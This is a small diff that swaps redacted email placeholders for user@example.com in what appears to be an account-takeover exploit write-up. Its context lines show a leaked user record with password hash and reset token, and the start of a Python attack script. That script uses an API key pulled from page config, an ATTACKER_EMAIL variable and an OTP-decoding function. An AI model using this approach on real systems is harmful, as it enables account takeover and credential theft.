@@ -179,7 +179,7 @@ for admin in super_admins:
 {
   "userId": 1,
   "userName": "jmartinez",
-  "email": "<EMAIL-REDACTED>",
+  "email": "user@example.com",
   "roleId": -1,
   "passwordHash": "68208b3c...",
   "resetAuth": "4mf9vCw3G7"
@@ -358,7 +358,7 @@ import requests, json, base64
 
 BASE = "https://目标api/"
 API_KEY = "从window.myConfig提取"
-ATTACKER_EMAIL = "<EMAIL-REDACTED>"
+ATTACKER_EMAIL = "user@example.com"
 HEADERS = {"Content-Type": "application/json", "DPApiKey": API_KEY}
 
 def decode_otp(b64):
